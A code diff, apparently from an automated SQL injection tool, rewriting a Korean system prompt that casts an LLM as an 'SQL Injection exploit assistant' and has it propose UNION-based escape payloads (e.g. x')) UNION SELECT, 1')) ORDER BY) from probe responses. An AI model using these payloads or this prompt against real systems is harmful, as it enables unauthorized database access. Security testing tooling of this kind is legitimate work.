@@ -25,16 +25,23 @@ _CLOSERS = ["", "'", "')", "'))", "'-- ", "')-- ", "'))-- ", '"', '")', ")", ")-
 
 _SYSTEM = (
     "너는 SQL Injection 익스플로잇 보조자다. 입력이 SQL 에 결합돼 SQLi 가 **이미 확정**됐으나,"
-    " 표준 UNION 컨텍스트로는 재구성에 실패했다. 아래 '차등 프로브 응답'은 여러 '닫기 후보'를"
-    " 주입한 결과다. **구문 에러가 사라져 OK 가 된 닫기가 올바른 컨텍스트 탈출**이다"
-    " (예: q=\"1'))-- \" 가 OK 면 `'))`+주석이 정답). 그 닫기로 UNION 스타일을 구성하라.\n"
-    "각 스타일은 3개 문자열: union_pre(‘UNION SELECT ’ 앞 접두), order_pre(‘정수’ 앞 접두로"
-    " ORDER BY 탐침용), suf(끝 주석). 예: 닫기가 `'))` 면 →"
-    " union_pre=\"x')) UNION SELECT \", order_pre=\"1')) ORDER BY \", suf=\"-- \".\n"
-    "에러를 없앤 닫기를 1순위로, 인접 변형(괄호 수±1)을 1~2개 더. 최대 4개.\n"
+    " 표준 UNION 컨텍스트로 재구성에 실패했다. 아래 '차등 프로브 응답'을 보고 주입 탈출 '닫기'"
+    " 후보를 **3~4개 다양하게** 제안하라.\n"
+    "**너는 정답 하나를 맞출 필요 없다** — 시스템이 각 후보를 실제 실행해 UNION 이 실행되는 것만"
+    " 센티넬로 골라낸다. 그러니 **정답이 후보 안에 들어가도록 폭넓게** 내라(precision 은 시스템이,"
+    " recall 은 네가). 주의: 'OK(에러없음)' 는 모호하다 — 문자열 안에 묻힌 무해한 `)`·`\"` 도 OK 라"
+    " OK 하나만 믿지 말고 아래 단서로 **여러 컨텍스트를 동시에** 후보화하라:\n"
+    "1) 따옴표: 어떤 따옴표(`'`/`\"`)가 구문 에러를 내나 → 문자열 구분자 후보. 단, 숫자 컨텍스트에서도"
+    " `'` 는 에러날 수 있으니 **따옴표형과 숫자형을 둘 다** 후보에 넣어라.\n"
+    "2) 괄호 깊이: 에러 꼬리(`near \"'%'\"`→`\"')%'\"`→`\"'))%'\"`)가 자라거나 OK 로 바뀌는 지점을"
+    " 참고해 괄호 0~2개를 다르게 섞어라.\n"
+    "대표 후보군(이 중 유망한 3~4개): `'` , `'))` , `)` , `))`.\n"
+    "각 스타일 3필드: union_pre=\"<리드><닫기> UNION SELECT \", order_pre=\"1<닫기> ORDER BY \","
+    " suf=\"-- \" (리드는 따옴표형이면 x, 숫자형이면 0).\n"
     "반드시 JSON 하나만:\n"
-    '{"styles":[{"ctx":"string-paren2","union_pre":"x\')) UNION SELECT ",'
-    '"order_pre":"1\')) ORDER BY ","suf":"-- "}]}\n'
+    '{"styles":[{"ctx":"string","union_pre":"x\' UNION SELECT ","order_pre":"1\' ORDER BY ","suf":"-- "},'
+    '{"ctx":"string-paren2","union_pre":"x\')) UNION SELECT ","order_pre":"1\')) ORDER BY ","suf":"-- "},'
+    '{"ctx":"numeric-paren","union_pre":"0) UNION SELECT ","order_pre":"1) ORDER BY ","suf":"-- "}]}\n'
     "- **읽기전용 SELECT/UNION 만.** INSERT/UPDATE/DELETE/DROP/; 등 쓰기·스택쿼리 금지.\n"
     "- JSON 객체 하나만, 그 외 텍스트 금지. 설명 금지."
 )
@@ -129,7 +136,8 @@ class LLMPoCAdvisor:
                 continue
             if "union select" not in up.lower():   # UNION 접두 형식 방어
                 continue
-            out.append((str(s.get("ctx") or "llm")[:40], up, op, sf))
+            ctx = str(s.get("ctx") or "").strip().strip(".").strip() or "llm-derived"
+            out.append((ctx[:40], up, op, sf))
         return out
 
 
